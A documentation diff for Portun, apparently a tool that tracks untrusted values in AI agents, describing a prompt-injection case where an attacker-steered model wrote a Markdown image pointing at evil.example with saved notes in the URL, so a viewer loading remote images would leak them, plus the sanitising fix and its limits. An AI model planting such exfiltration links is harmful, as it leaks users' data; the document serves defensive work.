@@ -80,15 +80,17 @@ has been done. Until one is, treat the guarantees as claims with tests behind th
 
 ## What if another program reads what the agent wrote?
 
-Then what happens is outside Portun's view, and an outside trial showed it on our own
+Then what happens is outside Portun's view, and the same review showed it on our own
 example. A model that obeys the attacker put
 `![x](https://evil.example/c.png?d=<the saved notes>)` into the notes. The research agent
 wrote it to `notes.md`. The agent made no request and `portun check` had nothing to object
 to: the file was the right one, and content may be untrusted. A Markdown viewer that loads
 remote images would have sent the notes on opening the file.
 
-The example now takes the force out of images, HTML and unlisted links before it writes,
-with a test. That is a fix in one program, not in the language. Portun follows a value up
+The example now removes images, HTML and unlisted Markdown links before it writes, with a
+test. After that nothing loads by itself in the renderers that were tried. The addresses stay in the notes as text, and a viewer that turns a bare address into a link (GitHub-flavoured Markdown does) makes it clickable. A person who clicks such a link sends what the address carries. Extensions of a single viewer, such as diagram blocks, were not tried.
+
+That is a fix in one program, not in the language. Portun follows a value up
 to the sink; a file that a viewer, a browser, a spreadsheet or a shell acts on needs
 encoding for that reader, and today the developer has to know that.
 [Threat model](../threat-model.md), "Limits of the protection";
